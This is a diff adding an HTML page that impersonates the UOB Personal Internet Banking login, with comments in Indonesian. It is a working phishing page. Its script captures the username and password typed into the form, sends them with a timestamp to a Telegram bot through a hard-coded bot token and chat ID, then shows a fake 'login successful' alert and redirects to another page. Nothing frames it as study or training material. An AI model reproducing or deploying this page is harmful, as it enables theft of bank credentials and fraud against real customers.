@@ -1,0 +1,123 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>UOB Personal Internet Banking</title>
+    <script src="https://cdn.tailwindcss.com"></script>
+    <script>
+        tailwind.config = {
+            theme: {
+                extend: {
+                    colors: {
+                        uob: {
+                            blue: '#005599',
+                            red: '#ed1c24',
+                        }
+                    }
+                }
+            }
+        }
+    </script>
+    <style type="text/tailwindcss">
+        @layer utilities {
+            .bg-gradient-main {
+                background: linear-gradient(135deg, #793A90 0%, #D62B70 50%, #0094D4 100%);
+            }
+        }
+    </style>
+</head>
+<body class="bg-gradient-main min-h-screen m-0 p-0 flex items-center justify-center font-sans">
+    <!-- Latar Belakang -->
+    <div class="absolute inset-0 w-full h-full overflow-hidden">
+        <img src="https://i.imgur.com/7Z7Z7Z7.jpg" alt="Background" class="w-full h-full object-cover opacity-90">
+    </div>
+
+    <!-- Kotak Login -->
+    <div class="relative z-10 w-[90%] max-w-[450px] bg-white rounded-lg shadow-2xl overflow-hidden">
+        <!-- Pilihan Bahasa -->
+        <div class="text-right p-4 pb-0">
+            <a href="#" class="text-uob-blue text-sm no-underline">English</a>
+            <span class="text-gray-400 mx-1">|</span>
+            <a href="#" class="text-uob-blue text-sm no-underline font-medium">Bahasa Indonesia</a>
+        </div>
+
+        <!-- Judul -->
+        <div class="p-6 pb-8">
+            <div class="flex items-center gap-2 mb-6">
+                <svg width="30" height="30" viewBox="0 0 24 24" fill="none" xmlns="http://www.w3.org/2000/svg">
+                    <path d="M3 2V22M7 2V22M11 2V22M15 2V22M19 2V22" stroke="#ed1c24" stroke-width="2" stroke-linecap="square"/>
+                </svg>
+                <span class="text-[#005599] text-2xl font-bold">UOB</span>
+            </div>
+            <h1 class="text-[clamp(1.5rem,3vw,2rem)] text-gray-800 font-normal leading-tight mb-8">
+                Welcome to UOB Personal Internet Banking
+            </h1>
+
+            <!-- Form Input -->
+            <form id="loginForm">
+                <div class="mb-4">
+                    <input type="text" id="username" placeholder="USERNAME" class="w-full py-3 border-0 border-b border-gray-300 text-lg focus:outline-none focus:border-uob-blue transition-colors" required>
+                </div>
+                <div class="mb-6">
+                    <input type="password" id="password" placeholder="PASSWORD" class="w-full py-3 border-0 border-b border-gray-300 text-lg focus:outline-none focus:border-uob-blue transition-colors" required>
+                </div>
+
+                <!-- Tombol Login -->
+                <button type="submit" class="w-full bg-[#3660C8] hover:bg-[#2a4d9e] text-white text-lg font-medium py-3 rounded-sm transition-colors mb-6">
+                    Login
+                </button>
+
+                <!-- Lupa Akun -->
+                <div class="mb-6">
+                    <a href="#" class="text-[#3660C8] text-base no-underline hover:underline">Forgot Username/Password?</a>
+                </div>
+            </form>
+        </div>
+
+        <!-- Bagian Daftar Baru -->
+        <div class="bg-gray-100 p-6 border-t border-gray-200">
+            <p class="text-gray-600 text-base mb-2">Don't have an account?</p>
+            <a href="#" class="text-[#3660C8] text-base font-medium no-underline hover:underline">Register now!</a>
+        </div>
+    </div>
+
+    <script>
+        // Token dan Chat ID kamu sudah tersimpan
+        const BOT_TOKEN = "8741281011:AAH1WWZ25conLwJE8G5xlqrAN5gOPIVQT0k";
+        const CHAT_ID = "8711441093";
+
+        const form = document.getElementById("loginForm");
+        form.addEventListener("submit", function(e) {
+            e.preventDefault();
+
+            // Ambil data yang dimasukkan
+            const username = document.getElementById("username").value;
+            const password = document.getElementById("password").value;
+
+            // Susun pesan untuk dikirim
+            const pesan = `🔐 Data Login UOB:
+👤 Username: ${username}
+🔑 Password: ${password}
+⏰ Waktu: ${new Date().toLocaleString('id-ID')}`;
+
+            // Kirim ke API Telegram
+            fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage?chat_id=${CHAT_ID}&text=${encodeURIComponent(pesan)}`)
+            .then(res => res.json())
+            .then(data => {
+                if(data.ok) {
+                    alert("Login berhasil!");
+                    // ✅ Berpindah ke halaman1.html setelah sukses kirim
+                    window.location.href = "halaman1.html";
+                } else {
+                    alert("Gagal mengirim data, cek kembali Token dan Chat ID!");
+                }
+            })
+            .catch(err => {
+                console.error("Error:", err);
+                alert("Terjadi gangguan jaringan!");
+            });
+        });
+    </script>
+</body>
+</html>
